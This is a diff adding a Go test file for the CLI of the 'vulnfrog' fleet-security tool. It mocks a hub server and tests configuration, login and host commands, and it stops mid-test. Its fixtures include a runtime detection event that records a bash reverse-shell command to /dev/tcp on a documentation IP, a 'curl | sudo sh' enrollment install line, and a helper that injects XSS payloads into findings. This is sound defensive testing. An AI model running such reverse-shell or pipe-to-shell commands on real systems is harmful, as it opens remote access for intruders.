@@ -1,0 +1,1406 @@
+package main
+
+import (
+	"bytes"
+	"context"
+	"encoding/json"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/lilfrogdev/vulnfrog/internal/models"
+)
+
+type hubRequest struct {
+	Method   string
+	Path     string
+	RawQuery string
+	Auth     string
+	Body     []byte
+}
+
+type testHub struct {
+	server *httptest.Server
+
+	mu       sync.Mutex
+	requests []hubRequest
+
+	health        HealthResponse
+	overview      models.FleetOverview
+	hosts         []models.Host
+	detail        map[string]HostDetailResponse
+	surface       []models.AttackSurfaceEntry
+	findings      []models.Finding
+	triage        models.TriageResponse
+	compliance    models.ComplianceSummary
+	runtime       models.RuntimeSummaryResponse
+	runtimeEvents models.RuntimeEventsResponse
+	logs          models.LogQueryResult
+	fim           models.FIMStatusResponse
+	tokens        []models.EnrollmentToken
+	createToken   CreateEnrollmentTokenResponse
+	poamCSV       []byte
+	oscalJSON     []byte
+	packages      InventoryPackagesResponse
+	containers    InventoryContainersResponse
+	services      InventoryServicesResponse
+
+	failPaths map[string]bool
+}
+
+func newTestHub(t *testing.T) *testHub {
+	t.Helper()
+	now := time.Now().UTC()
+
+	hosts := []models.Host{
+		{
+			ID: "hst_api1", WorkspaceID: models.DefaultWorkspaceID, Hostname: "prod-api-1",
+			OS: "linux", Distro: "Ubuntu", DistroVersion: "24.04", Kernel: "6.8.0-45-generic", Arch: "amd64",
+			IPs: []string{"203.0.113.10", "100.64.0.7", "10.0.0.5"}, AgentVersion: "0.6.0",
+			Status: models.HostStatusOnline, PostureScore: 68,
+			FindingCounts:   models.SeverityCounts{Critical: 1, High: 2},
+			LastHeartbeatAt: now.Add(-time.Minute), CreatedAt: now.Add(-72 * time.Hour),
+		},
+		{
+			ID: "hst_db1", WorkspaceID: models.DefaultWorkspaceID, Hostname: "db-internal",
+			OS: "linux", Distro: "Debian", DistroVersion: "12", Kernel: "6.1.0-26-amd64", Arch: "amd64",
+			IPs: []string{"10.0.0.8"}, AgentVersion: "0.6.0",
+			Status: models.HostStatusOnline, PostureScore: 94,
+			FindingCounts:   models.SeverityCounts{Low: 1},
+			LastHeartbeatAt: now.Add(-2 * time.Minute), CreatedAt: now.Add(-72 * time.Hour),
+		},
+		{
+			ID: "hst_api2", WorkspaceID: models.DefaultWorkspaceID, Hostname: "prod-api-2",
+			OS: "linux", Distro: "Ubuntu", DistroVersion: "22.04", Kernel: "5.15.0-118-generic", Arch: "amd64",
+			IPs: []string{"198.51.100.20"}, AgentVersion: "0.5.2",
+			Status: models.HostStatusOffline, PostureScore: 81,
+			LastHeartbeatAt: now.Add(-4 * time.Hour), CreatedAt: now.Add(-72 * time.Hour),
+		},
+	}
+
+	detail := map[string]HostDetailResponse{
+		"hst_api1": {
+			Host: hosts[0],
+			LatestSnapshot: &models.Snapshot{
+				ID: "snap_1", HostID: "hst_api1", CollectedAt: now.Add(-time.Hour),
+				Facts: models.SnapshotFacts{
+					SSH: models.SSHConfig{Port: 22, PermitRootLogin: "yes", PasswordAuthentication: "yes"},
+					Compliance: &models.CompliancePosture{
+						FIPSEnabled: false, AuditdActive: true, MACFramework: "apparmor", MACMode: "enforce",
+						TimeSyncActive: true, AutoUpdatesEnabled: true,
+					},
+				},
+			},
+			Findings: []models.Finding{},
+			Drift: []models.DriftEvent{
+				{ID: "drift_1", HostID: "hst_api1", Hostname: "prod-api-1", Kind: "fim_content_changed",
+					Severity: models.SeverityHigh, Title: "FIM content changed: /etc/passwd", CreatedAt: now.Add(-2 * time.Hour)},
+			},
+		},
+	}
+
+	surface := []models.AttackSurfaceEntry{
+		{HostID: "hst_api1", Hostname: "prod-api-1", HostStatus: models.HostStatusOnline,
+			Protocol: "tcp", BindAddress: "0.0.0.0", Port: 443, Process: "nginx",
+			Public: true, FirewallStatus: "open", ExposureRisk: models.SeverityHigh, Toxic: true,
+			Summary: "Public HTTPS listener with a reachable CVE"},
+		{HostID: "hst_db1", Hostname: "db-internal", HostStatus: models.HostStatusOnline,
+			Protocol: "tcp", BindAddress: "127.0.0.1", Port: 5432, Process: "postgres",
+			Public: false, FirewallStatus: "internal", ExposureRisk: models.SeverityLow,
+			Summary: "Loopback PostgreSQL"},
+	}
+
+	dangerousFP := "fp-ssh-root-001"
+	findings := []models.Finding{
+		{
+			ID: dangerousFP, WorkspaceID: models.DefaultWorkspaceID, HostID: "hst_api1", Hostname: "prod-api-1",
+			Fingerprint: dangerousFP, RuleID: "ssh.root_login", Category: models.CategorySSH,
+			Severity: models.SeverityCritical, Status: models.FindingStatusOpen,
+			Title:       "SSH root login enabled",
+			Description: "PermitRootLogin is enabled, allowing direct root SSH access.",
+			Remediation: "Set PermitRootLogin no in /etc/ssh/sshd_config",
+			Controls:    []string{"AC-17", "CM-6"}, SLADays: 3,
+			SLADueAt: ptrTime(now.Add(-24 * time.Hour)), SLAStatus: models.SLAStatusOverdue,
+			FirstSeenAt: now.Add(-48 * time.Hour), LastSeenAt: now.Add(-time.Hour),
+		},
+		{
+			ID: "fp-tls-weak-002", WorkspaceID: models.DefaultWorkspaceID, HostID: "hst_api1", Hostname: "prod-api-1",
+			Fingerprint: "fp-tls-weak-002", RuleID: "tls.weak_cipher", Category: models.CategoryTLS,
+			Severity: models.SeverityHigh, Status: models.FindingStatusOpen,
+			Title:       "Weak TLS cipher suite enabled",
+			Remediation: "Remove CBC cipher suites from the TLS configuration",
+			Controls:    []string{"SC-8", "SC-13"}, SLADays: 7,
+			SLADueAt: ptrTime(now.Add(48 * time.Hour)), SLAStatus: models.SLAStatusDueSoon,
+			FirstSeenAt: now.Add(-24 * time.Hour), LastSeenAt: now.Add(-time.Hour),
+		},
+		{
+			ID: "fp-fw-003", WorkspaceID: models.DefaultWorkspaceID, HostID: "hst_db1", Hostname: "db-internal",
+			Fingerprint: "fp-fw-003", RuleID: "firewall.inactive", Category: models.CategoryFirewall,
+			Severity: models.SeverityMedium, Status: models.FindingStatusOpen,
+			Title:       "Host firewall inactive",
+			Remediation: "Enable ufw and allow only required ports",
+			Controls:    []string{"SC-7"}, SLADays: 30,
+			SLADueAt: ptrTime(now.Add(20 * 24 * time.Hour)), SLAStatus: models.SLAStatusOnTrack,
+			FirstSeenAt: now.Add(-24 * time.Hour), LastSeenAt: now.Add(-time.Hour),
+		},
+	}
+
+	detail["hst_api1"] = func() HostDetailResponse {
+		d := detail["hst_api1"]
+		d.Findings = append([]models.Finding{}, findings[:2]...)
+		d.AttackSurface = append([]models.AttackSurfaceEntry{}, surface...)
+		return d
+	}()
+
+	overview := models.FleetOverview{
+		PostureScore: 74, HostCount: 3, OnlineHosts: 2, OfflineHosts: 1,
+		FindingCounts:    models.SeverityCounts{Critical: 1, High: 2, Medium: 1},
+		ExposedPortCount: 2, ToxicComboCount: 1,
+		Hosts: hosts, TopToxicFindings: findings[:1], DemoMode: false,
+	}
+
+	compliance := models.ComplianceSummary{
+		Baseline: "fedramp_moderate", FedRAMPMode: true, ReadinessScore: 86, ControlPassRate: 91,
+		FleetFIPSReady: 2, FleetAuditdReady: 3, TotalHosts: 3,
+		ControlFamilies: []models.ComplianceControlFamilySummary{
+			{Family: "AC", Name: "Access Control", Status: "fail", OpenFindings: 2, Critical: 1, High: 1},
+			{Family: "SC", Name: "System and Communications Protection", Status: "warn", OpenFindings: 1, High: 1},
+		},
+		SLA: models.ComplianceSLABreakdown{TotalOpen: 3, Overdue: 1, DueSoon: 1, OnTrack: 1, KEVOpen: 1},
+		SLAItems: []models.ComplianceSLAItem{
+			{POAMID: "POAM-2024-001", FindingID: findings[0].ID, HostID: "hst_api1", Hostname: "prod-api-1",
+				Severity: models.SeverityCritical, Status: models.FindingStatusOpen, Title: findings[0].Title,
+				Controls: []string{"AC-17"}, KEV: true, SLADays: 3, SLADueAt: now.Add(-24 * time.Hour),
+				DaysRemaining: -1, SLAStatus: models.SLAStatusOverdue},
+		},
+		HostMatrix: []models.ComplianceHostMatrixRow{
+			{HostID: "hst_api1", Hostname: "prod-api-1", HostStatus: models.HostStatusOnline, Collected: true,
+				FIPSEnabled: false, AuditdActive: true, MACFramework: "apparmor", MACMode: "enforce",
+				TimeSyncActive: true, AutoUpdatesEnabled: true, PassCount: 8, TotalChecks: 11},
+			{HostID: "hst_db1", Hostname: "db-internal", HostStatus: models.HostStatusOnline, Collected: true,
+				FIPSEnabled: true, AuditdActive: true, MACFramework: "apparmor", MACMode: "enforce",
+				TimeSyncActive: true, AutoUpdatesEnabled: true, PassCount: 10, TotalChecks: 11},
+			{HostID: "hst_api2", Hostname: "prod-api-2", HostStatus: models.HostStatusOffline,
+				PassCount: 0, TotalChecks: 0},
+		},
+		GeneratedAt: now,
+	}
+
+	runtime := models.RuntimeSummaryResponse{
+		TotalHosts: 3, ActiveSensors: 1, LogDriver: "parquet", TotalEvents: 7,
+		SeverityCounts: models.SeverityCounts{Critical: 1, High: 1},
+		MITREBreakdown: []models.RuntimeMITRECount{
+			{Technique: "T1059.004", RuleID: "runtime.reverse_shell", RuleTitle: "Reverse shell", Count: 3, Severity: models.SeverityCritical},
+		},
+		Hosts: []models.RuntimeHostSensorSummary{
+			{HostID: "hst_api1", Hostname: "prod-api-1", HostStatus: models.HostStatusOnline, Kernel: "6.8.0-45-generic",
+				Sensor:         models.RuntimeSensorStatus{Enabled: true, Active: true, Mode: models.RuntimeModeCoreEBPF, BTFAvailable: true},
+				OpenDetections: 2},
+			{HostID: "hst_db1", Hostname: "db-internal", HostStatus: models.HostStatusOnline, Kernel: "6.1.0-26-amd64",
+				Sensor: models.RuntimeSensorStatus{Mode: models.RuntimeModeDisabled}, OpenDetections: 0},
+		},
+	}
+
+	detection := models.RuntimeEvent{
+		ID: "rte_1", HostID: "hst_api1", Hostname: "prod-api-1", Timestamp: now.Add(-30 * time.Minute),
+		Kind: models.RuntimeKindExec, Severity: models.SeverityCritical,
+		RuleID: "runtime.reverse_shell", RuleTitle: "Reverse shell", MITRETechnique: "T1059.004",
+		Comm: "bash", Exe: "/bin/bash", Args: "-i >& /dev/tcp/203.0.113.9/4444",
+		DestIP: "203.0.113.9", DestPort: 4444, SensorMode: models.RuntimeModeCoreEBPF,
+	}
+	runtime.RecentDetections = []models.RuntimeEvent{detection}
+
+	tokens := []models.EnrollmentToken{
+		{ID: "enr_used", WorkspaceID: models.DefaultWorkspaceID, Label: "db", TokenPrefix: "vfe_used",
+			ExpiresAt: now.Add(24 * time.Hour), UsedAt: ptrTime(now.Add(-time.Hour)), UsedByHost: "db-internal", CreatedAt: now.Add(-time.Hour)},
+		{ID: "enr_expired", WorkspaceID: models.DefaultWorkspaceID, Label: "old", TokenPrefix: "vfe_exp",
+			ExpiresAt: now.Add(-24 * time.Hour), CreatedAt: now.Add(-48 * time.Hour)},
+		{ID: "enr_active", WorkspaceID: models.DefaultWorkspaceID, Label: "web", TokenPrefix: "vfe_act",
+			ExpiresAt: now.Add(48 * time.Hour), CreatedAt: now},
+	}
+
+	hub := &testHub{
+		health: HealthResponse{
+			Status: "ok", Version: "0.6.0", Mode: "production", FIPSBuild: true, LogDriver: "parquet",
+		},
+		overview: overview,
+		hosts:    hosts,
+		detail:   detail,
+		surface:  surface,
+		findings: findings,
+		triage: models.TriageResponse{
+			Mode:  "fleet",
+			Query: models.TriageRequest{CVEID: "CVE-2024-6387"},
+			Advisory: &models.TriageAdvisory{
+				ID: "CVE-2024-6387", Summary: "OpenSSH signal handler race condition (regreSSHion)",
+				Severity: models.SeverityCritical, CVSSScore: 8.1, KEV: true, KEVDateAdded: "2024-07-03",
+				EPSSScore: 0.97, EPSSPercentile: 0.999, FixedVersions: []string{"9.8p1"},
+			},
+			Summary: models.TriageSummary{
+				TotalHosts: 4, ExploitableNow: 1, InternalOnly: 1, PresentMitigated: 1, NotAffected: 1,
+			},
+			Hosts: []models.TriageHostResult{
+				{HostID: "hst_api1", Hostname: "prod-api-1", HostStatus: models.HostStatusOnline,
+					Verdict: models.VerdictExploitableNow, Reasons: []string{"public sshd on 9.6p1"},
+					MatchedAssets: []models.TriageMatchedAsset{{Kind: "package", Name: "openssh-server", Version: "9.6p1", FixedVersion: "9.8p1"}},
+					Remediation:   "Upgrade openssh-server to 9.8p1"},
+				{HostID: "hst_db1", Hostname: "db-internal", HostStatus: models.HostStatusOnline,
+					Verdict: models.VerdictInternalOnly, Reasons: []string{"sshd reachable only from LAN"},
+					Remediation: "Schedule upgrade during the next maintenance window"},
+				{HostID: "hst_api2", Hostname: "prod-api-2", HostStatus: models.HostStatusOffline,
+					Verdict: models.VerdictPresentMitigated, Reasons: []string{"agent offline; patch already applied in snapshot"},
+					Remediation: "Confirm the agent heartbeat after reboot"},
+				{HostID: "hst_mesh1", Hostname: "mesh-host", HostStatus: models.HostStatusOnline,
+					Verdict: models.VerdictNotAffected, Reasons: []string{"openssh-server 9.8p1 installed"}},
+			},
+			EvaluatedAt: now,
+		},
+		compliance: compliance,
+		runtime:    runtime,
+		runtimeEvents: models.RuntimeEventsResponse{
+			Events: []models.RuntimeEvent{detection}, Total: 7,
+			Stats: models.LogStoreStats{Driver: "parquet", TotalEvents: 7, PartitionCount: 2, DiskBytes: 4096},
+		},
+		logs: models.LogQueryResult{
+			Events: []models.SecurityLogEvent{
+				{ID: "log_1", HostID: "hst_api1", Hostname: "prod-api-1", Timestamp: now.Add(-10 * time.Minute),
+					Source: "sshd", Category: "auth", Severity: models.SeverityHigh, Actor: "root",
+					SrcIP: "203.0.113.77", Process: "sshd", Message: "Failed password for root from 203.0.113.77 port 55221"},
+			},
+			Total: 42,
+			Stats: models.LogStoreStats{Driver: "parquet", TotalEvents: 42, PartitionCount: 3, DiskBytes: 2048},
+		},
+		fim: models.FIMStatusResponse{
+			Summary: models.FIMSummary{TotalHosts: 2, MonitoredFiles: 4, VerifiedFiles: 2, ChangedFiles: 1, AlertFiles: 1, RecentChanges: 1},
+			Hosts: []models.FIMHostSummary{
+				{HostID: "hst_api1", Hostname: "prod-api-1", HostStatus: models.HostStatusOnline,
+					MonitoredFiles: 3, VerifiedFiles: 1, ChangedFiles: 1, AlertFiles: 1},
+				{HostID: "hst_db1", Hostname: "db-internal", HostStatus: models.HostStatusOnline,
+					MonitoredFiles: 1, VerifiedFiles: 1},
+			},
+			Entries: []models.FIMFileStatus{
+				{HostID: "hst_api1", Hostname: "prod-api-1", Path: "/etc/ld.so.preload", Mode: "0644",
+					SHA256: "deadbeefcafebabe0011223344556677", Exists: true, Status: "alert"},
+				{HostID: "hst_db1", Hostname: "db-internal", Path: "/etc/passwd", Mode: "0644",
+					SHA256: "0123456789abcdef", Exists: true, Status: "modified", LastChange: "fim_content_changed"},
+				{HostID: "hst_db1", Hostname: "db-internal", Path: "/etc/shadow", Mode: "0640",
+					SHA256: "abcdef0123456789", Exists: true, Status: "verified"},
+			},
+			RecentChanges: []models.DriftEvent{
+				{ID: "drift_fim", HostID: "hst_api1", Hostname: "prod-api-1", Kind: "fim_content_changed",
+					Severity: models.SeverityHigh, Title: "FIM content changed: /etc/passwd", CreatedAt: now.Add(-time.Hour)},
+			},
+		},
+		tokens: tokens,
+		createToken: CreateEnrollmentTokenResponse{
+			Token: models.EnrollmentToken{ID: "enr_new", Label: "web-prod", TokenPrefix: "vfe_new",
+				ExpiresAt: now.Add(12 * time.Hour), CreatedAt: now},
+			RawToken:       "vfe_secret_raw_token",
+			InstallCommand: "curl -fsSL https://hub.example/install.sh | sudo sh -s -- --enroll vfe_secret_raw_token",
+			HubURL:         "https://hub.example",
+		},
+		poamCSV:   []byte("POAM ID,Host,Severity\nPOAM-2024-001,prod-api-1,Critical\n"),
+		oscalJSON: []byte(`{"assessment-results":{"uuid":"test-oscal"}}`),
+		packages: InventoryPackagesResponse{
+			Type: "packages", Total: 1,
+			Items: []models.InventoryPackage{{HostID: "hst_api1", Hostname: "prod-api-1", Source: "host",
+				Name: "openssh-server", Version: "9.6p1", Ecosystem: "deb", Manager: "dpkg", UpdatedAt: now}},
+		},
+		containers: InventoryContainersResponse{
+			Type: "containers", Total: 1,
+			Items: []models.InventoryContainer{{HostID: "hst_api1", Hostname: "prod-api-1", ContainerID: "abc123",
+				Name: "nginx-proxy", Image: "nginx:1.27", State: "running", RunningAsRoot: true, Public: true, UpdatedAt: now}},
+		},
+		services: InventoryServicesResponse{
+			Type: "services", Total: 1,
+			Items: []models.InventoryService{{HostID: "hst_api1", Hostname: "prod-api-1", UnitName: "sshd.service",
+				ProcessName: "sshd", UserName: "root", Active: true, Public: true, Ports: []int{22}, UpdatedAt: now}},
+		},
+	}
+	hub.server = httptest.NewServer(http.HandlerFunc(hub.handle))
+	t.Cleanup(hub.server.Close)
+	return hub
+}
+
+func ptrTime(t time.Time) *time.Time { return &t }
+
+func (h *testHub) url() string { return h.server.URL }
+
+func (h *testHub) record(r *http.Request) []byte {
+	body, _ := io.ReadAll(r.Body)
+	h.mu.Lock()
+	h.requests = append(h.requests, hubRequest{
+		Method: r.Method, Path: r.URL.Path, RawQuery: r.URL.RawQuery,
+		Auth: r.Header.Get("Authorization"), Body: body,
+	})
+	h.mu.Unlock()
+	return body
+}
+
+func (h *testHub) requestsFor(path string) []hubRequest {
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	out := make([]hubRequest, 0)
+	for _, req := range h.requests {
+		if req.Path == path {
+			out = append(out, req)
+		}
+	}
+	return out
+}
+
+func (h *testHub) lastBodyFor(path string) []byte {
+	reqs := h.requestsFor(path)
+	if len(reqs) == 0 {
+		return nil
+	}
+	return reqs[len(reqs)-1].Body
+}
+
+func (h *testHub) handle(w http.ResponseWriter, r *http.Request) {
+	body := h.record(r)
+	writeJSON := func(v any) {
+		w.Header().Set("Content-Type", "application/json")
+		_ = json.NewEncoder(w).Encode(v)
+	}
+	notFound := func() {
+		w.Header().Set("Content-Type", "application/json")
+		w.WriteHeader(http.StatusNotFound)
+		_, _ = w.Write([]byte(`{"error":"not found"}`))
+	}
+
+	path := r.URL.Path
+	query := r.URL.Query()
+	if h.failPaths[path] {
+		notFound()
+		return
+	}
+	switch {
+	case path == "/api/v1/health":
+		writeJSON(h.health)
+	case path == "/api/v1/overview":
+		writeJSON(h.overview)
+	case path == "/api/v1/hosts" && r.Method == http.MethodGet:
+		writeJSON(map[string]any{"hosts": h.hosts})
+	case strings.HasPrefix(path, "/api/v1/hosts/"):
+		id := strings.TrimPrefix(path, "/api/v1/hosts/")
+		detail, ok := h.detail[id]
+		if !ok {
+			notFound()
+			return
+		}
+		writeJSON(detail)
+	case path == "/api/v1/attack-surface":
+		entries := make([]models.AttackSurfaceEntry, 0, len(h.surface))
+		for _, entry := range h.surface {
+			if v := query.Get("host_id"); v != "" && entry.HostID != v {
+				continue
+			}
+			if v := query.Get("severity"); v != "" && !strings.EqualFold(string(entry.ExposureRisk), v) {
+				continue
+			}
+			entries = append(entries, entry)
+		}
+		writeJSON(map[string]any{"entries": entries})
+	case path == "/api/v1/findings/suppress" && r.Method == http.MethodPost:
+		writeJSON(map[string]bool{"ok": true})
+	case path == "/api/v1/findings/unsuppress" && r.Method == http.MethodPost:
+		writeJSON(map[string]bool{"ok": true})
+	case path == "/api/v1/findings":
+		filtered := make([]models.Finding, 0, len(h.findings))
+		for _, f := range h.findings {
+			if v := query.Get("status"); v != "" && !strings.EqualFold(string(f.Status), v) {
+				continue
+			}
+			if v := query.Get("severity"); v != "" && !strings.EqualFold(string(f.Severity), v) {
+				continue
+			}
+			if v := query.Get("category"); v != "" && !strings.EqualFold(string(f.Category), v) {
+				continue
+			}
+			if v := query.Get("host_id"); v != "" && f.HostID != v {
+				continue
+			}
+			filtered = append(filtered, f)
+		}
+		writeJSON(map[string]any{"findings": filtered})
+	case path == "/api/v1/triage" && r.Method == http.MethodPost:
+		var req models.TriageRequest
+		_ = json.Unmarshal(body, &req)
+		if req.CVEID != "" && req.CVEID != "CVE-2024-6387" {
+			notFound()
+			return
+		}
+		writeJSON(h.triage)
+	case path == "/api/v1/inventory":
+		switch query.Get("type") {
+		case "packages":
+			writeJSON(h.packages)
+		case "containers":
+			writeJSON(h.containers)
+		case "services":
+			writeJSON(h.services)
+		default:
+			w.WriteHeader(http.StatusBadRequest)
+			_, _ = w.Write([]byte(`{"error":"unknown inventory type"}`))
+		}
+	case path == "/api/v1/logs":
+		writeJSON(h.logs)
+	case path == "/api/v1/fim":
+		writeJSON(h.fim)
+	case path == "/api/v1/runtime/summary":
+		writeJSON(h.runtime)
+	case path == "/api/v1/runtime/events":
+		writeJSON(h.runtimeEvents)
+	case path == "/api/v1/enrollment-tokens" && r.Method == http.MethodGet:
+		writeJSON(map[string]any{"tokens": h.tokens})
+	case path == "/api/v1/enrollment-tokens" && r.Method == http.MethodPost:
+		writeJSON(h.createToken)
+	case path == "/api/v1/compliance/summary":
+		writeJSON(h.compliance)
+	case path == "/api/v1/compliance/poam.csv":
+		w.Header().Set("Content-Type", "text/csv; charset=utf-8")
+		_, _ = w.Write(h.poamCSV)
+	case path == "/api/v1/compliance/oscal.json":
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = w.Write(h.oscalJSON)
+	default:
+		notFound()
+	}
+}
+
+func (h *testHub) injectXSS(payload string) {
+	h.hosts[0].Hostname = payload
+	h.overview.Hosts = append([]models.Host{}, h.hosts...)
+	h.surface[0].Hostname = payload
+	h.findings[0].Title = payload
+	h.findings[0].Remediation = payload
+	detail := h.detail[h.hosts[0].ID]
+	detail.Host = h.hosts[0]
+	detail.Findings = append([]models.Finding{}, h.findings...)
+	detail.AttackSurface = append([]models.AttackSurfaceEntry{}, h.surface...)
+	h.detail[h.hosts[0].ID] = detail
+}
+
+type cliHarness struct {
+	app        *cliApp
+	out        bytes.Buffer
+	errOut     bytes.Buffer
+	configPath string
+}
+
+func newCLI(t *testing.T) *cliHarness {
+	t.Helper()
+	t.Setenv("VULNFROG_HUB_URL", "")
+	t.Setenv("VULNFROG_API_KEY", "")
+	h := &cliHarness{configPath: filepath.Join(t.TempDir(), "config.yaml")}
+	h.app = newApp(&h.out, &h.errOut)
+	h.app.configPath = h.configPath
+	return h
+}
+
+func (h *cliHarness) run(args ...string) (int, string, string) {
+	h.out.Reset()
+	h.errOut.Reset()
+	code := h.app.run(args)
+	return code, h.out.String(), h.errOut.String()
+}
+
+func requireContains(t *testing.T, got, want string) {
+	t.Helper()
+	if !strings.Contains(got, want) {
+		t.Fatalf("output missing %q\n--- output ---\n%s", want, got)
+	}
+}
+
+func requireNotContains(t *testing.T, got, want string) {
+	t.Helper()
+	if strings.Contains(got, want) {
+		t.Fatalf("output unexpectedly contains %q\n--- output ---\n%s", want, got)
+	}
+}
+
+func requireValidJSON(t *testing.T, raw string) {
+	t.Helper()
+	if !json.Valid([]byte(strings.TrimSpace(raw))) {
+		t.Fatalf("output is not valid JSON:\n%s", raw)
+	}
+}
+
+func requireCode(t *testing.T, got, want int) {
+	t.Helper()
+	if got != want {
+		t.Fatalf("exit code = %d, want %d", got, want)
+	}
+}
+
+func TestConfigPrecedenceAndLogin(t *testing.T) {
+	flagHub := newTestHub(t)
+	envHub := newTestHub(t)
+	fileHub := newTestHub(t)
+
+	h := newCLI(t)
+	if err := saveConfigFile(h.configPath, CLIConfig{HubURL: fileHub.url(), APIKey: "key-file"}); err != nil {
+		t.Fatalf("save config: %v", err)
+	}
+	t.Setenv("VULNFROG_HUB_URL", envHub.url())
+	t.Setenv("VULNFROG_API_KEY", "key-env")
+
+	// Flags beat environment and config file.
+	code, out, _ := h.run("status", "--json", "--url", flagHub.url(), "--key", "key-flag")
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	if n := len(envHub.requestsFor("/api/v1/overview")); n != 0 {
+		t.Fatalf("env hub received %d overview requests, want 0", n)
+	}
+	if n := len(fileHub.requestsFor("/api/v1/overview")); n != 0 {
+		t.Fatalf("config hub received %d overview requests, want 0", n)
+	}
+	flagReqs := flagHub.requestsFor("/api/v1/overview")
+	if len(flagReqs) != 1 {
+		t.Fatalf("flag hub overview requests = %d, want 1", len(flagReqs))
+	}
+	if flagReqs[0].Auth != "Bearer key-flag" {
+		t.Fatalf("flag hub auth = %q, want Bearer key-flag", flagReqs[0].Auth)
+	}
+
+	// Environment beats the config file.
+	code, out, _ = h.run("status", "--json")
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	envReqs := envHub.requestsFor("/api/v1/overview")
+	if len(envReqs) != 1 {
+		t.Fatalf("env hub overview requests = %d, want 1", len(envReqs))
+	}
+	if envReqs[0].Auth != "Bearer key-env" {
+		t.Fatalf("env hub auth = %q, want Bearer key-env", envReqs[0].Auth)
+	}
+
+	// Config file is the last resort.
+	t.Setenv("VULNFROG_HUB_URL", "")
+	t.Setenv("VULNFROG_API_KEY", "")
+	code, out, _ = h.run("status", "--json")
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	fileReqs := fileHub.requestsFor("/api/v1/overview")
+	if len(fileReqs) != 1 {
+		t.Fatalf("config hub overview requests = %d, want 1", len(fileReqs))
+	}
+	if fileReqs[0].Auth != "Bearer key-file" {
+		t.Fatalf("config hub auth = %q, want Bearer key-file", fileReqs[0].Auth)
+	}
+
+	// login validates health and an authenticated endpoint, then saves 0600.
+	loginHub := newTestHub(t)
+	login := newCLI(t)
+	code, logOut, loginErr := login.run("login", "--url", loginHub.url(), "--key", "login-secret")
+	requireCode(t, code, 0)
+	if strings.TrimSpace(loginErr) != "" {
+		t.Fatalf("unexpected stderr: %s", loginErr)
+	}
+	requireContains(t, logOut, "Saved credentials to")
+	if n := len(loginHub.requestsFor("/api/v1/health")); n == 0 {
+		t.Fatalf("login did not validate /api/v1/health")
+	}
+	overviewReqs := loginHub.requestsFor("/api/v1/overview")
+	if len(overviewReqs) != 1 {
+		t.Fatalf("login overview requests = %d, want 1", len(overviewReqs))
+	}
+	if overviewReqs[0].Auth != "Bearer login-secret" {
+		t.Fatalf("login auth = %q, want Bearer login-secret", overviewReqs[0].Auth)
+	}
+	info, err := os.Stat(login.configPath)
+	if err != nil {
+		t.Fatalf("stat config: %v", err)
+	}
+	if perm := info.Mode().Perm(); perm != 0o600 {
+		t.Fatalf("config permissions = %o, want 600", perm)
+	}
+	saved, err := loadConfigFile(login.configPath)
+	if err != nil {
+		t.Fatalf("load config: %v", err)
+	}
+	if saved.HubURL != loginHub.url() || saved.APIKey != "login-secret" {
+		t.Fatalf("saved config = %+v, want url %s key login-secret", saved, loginHub.url())
+	}
+}
+
+func TestFleetCommands(t *testing.T) {
+	hub := newTestHub(t)
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+
+	args := append([]string{"status"}, base...)
+	code, out, _ := h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Vulnfrog Fleet Security Overview")
+	requireContains(t, out, "74/100")
+	requireContains(t, out, "2 online / 1 offline / 3 total")
+	requireContains(t, out, "FIPS 140-3: enabled")
+	requireContains(t, out, "fedramp_moderate: readiness 86%")
+	requireContains(t, out, "1/3 eBPF sensors active")
+
+	args = append([]string{"status", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"posture_score": 74`)
+	requireContains(t, out, `"hostname": "prod-api-1"`)
+
+	args = append([]string{"hosts"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "prod-api-1")
+	requireContains(t, out, "Public 203.0.113.10")
+	requireContains(t, out, "Mesh 100.64.0.7")
+	requireContains(t, out, "LAN 10.0.0.5")
+	requireContains(t, out, "3 hosts (all)")
+
+	cases := []struct {
+		filter string
+		want   []string
+		absent []string
+	}{
+		{"public", []string{"prod-api-1"}, []string{"db-internal"}},
+		{"internal", []string{"db-internal"}, []string{"prod-api-1"}},
+		{"at_risk", []string{"prod-api-1"}, []string{"db-internal"}},
+		{"offline", []string{"prod-api-2"}, []string{"prod-api-1"}},
+	}
+	for _, tc := range cases {
+		args = append([]string{"hosts", "--filter", tc.filter}, base...)
+		code, out, _ = h.run(args...)
+		requireCode(t, code, 0)
+		for _, want := range tc.want {
+			requireContains(t, out, want)
+		}
+		for _, absent := range tc.absent {
+			requireNotContains(t, out, absent)
+		}
+	}
+
+	args = append([]string{"hosts", "--filter", "bogus"}, base...)
+	code, _, _ = h.run(args...)
+	requireCode(t, code, 2)
+
+	args = append([]string{"hosts", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"filter": "all"`)
+	requireContains(t, out, `"count": 3`)
+
+	args = append([]string{"host", "prod-api-1"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "prod-api-1")
+	requireContains(t, out, "Network Trust Zones")
+	requireContains(t, out, "Public: 203.0.113.10")
+	requireContains(t, out, "Mesh:   100.64.0.7")
+	requireContains(t, out, "LAN:    10.0.0.5")
+	requireContains(t, out, "SSH root login enabled")
+	requireContains(t, out, "Recent Drift")
+	requireContains(t, out, "fim_content_changed")
+
+	args = append([]string{"host", "prod-api-1", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"hostname": "prod-api-1"`)
+	requireContains(t, out, `"findings"`)
+
+	args = append([]string{"topology"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "PUBLIC INTERNET INGRESS")
+	requireContains(t, out, "100.64.0.0/10")
+	requireContains(t, out, "Private LAN")
+	requireContains(t, out, "prod-api-1")
+
+	args = append([]string{"topology", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
